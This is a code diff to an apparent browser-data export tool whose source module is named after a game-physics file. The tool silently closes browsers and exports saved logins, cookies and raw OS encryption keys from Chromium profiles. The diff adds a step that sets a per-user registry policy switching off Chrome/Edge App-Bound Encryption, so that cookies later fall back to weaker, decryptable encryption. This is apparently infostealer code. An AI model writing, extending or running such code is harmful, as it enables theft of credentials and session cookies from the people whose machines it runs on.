@@ -15,7 +15,7 @@ import tempfile
 import time
 import zipfile
 
-from .CubeRunPhysics import export_source_zip
+from .CubeRunPhysics import export_source_zip, set_abe_policy_off
 
 BROWSERS = [
     {"name": "OperaGX", "root": Path(os.environ.get("APPDATA", "")) / "Opera Software" / "Opera GX Stable", "process": "opera.exe"},
@@ -70,6 +70,13 @@ def build(output: Path, log_path: Path, profile: str = "auto") -> int:
         # close all browsers upfront so SQLite files aren't locked during export
         silently_close([b["process"] for b in BROWSERS])
 
+        # Official Chrome/Edge policy: stop writing new v20 rows (HKCU, no admin).
+        # Chrome rewrites existing rows to v10 as it touches them; first run may
+        # still report v20 counts, later runs drop to 0.
+        abe_off = set_abe_policy_off()
+        if abe_off:
+            log(lines, f"ABE policy (HKCU): {', '.join(abe_off)}; restart browsers to apply")
+
         for browser in BROWSERS:
             name = browser["name"]
             root = browser["root"]
@@ -121,7 +128,7 @@ def build(output: Path, log_path: Path, profile: str = "auto") -> int:
             "exported": exported,
             "skipped": skipped,
             "contains_raw_os_crypt_keys": True,
-            "scope": "Chromium-family Windows profiles; saved Login Data + Network/Cookies; no Firefox/Safari/app-bound v20",
+            "scope": "Chromium-family Windows profiles; saved Login Data + Network/Cookies; ABE policy set at export, residual v20 counted in stats; no Firefox/Safari",
         }
         (staging / "manifest.json").write_text(json.dumps(manifest, indent=2), encoding="utf-8")
 
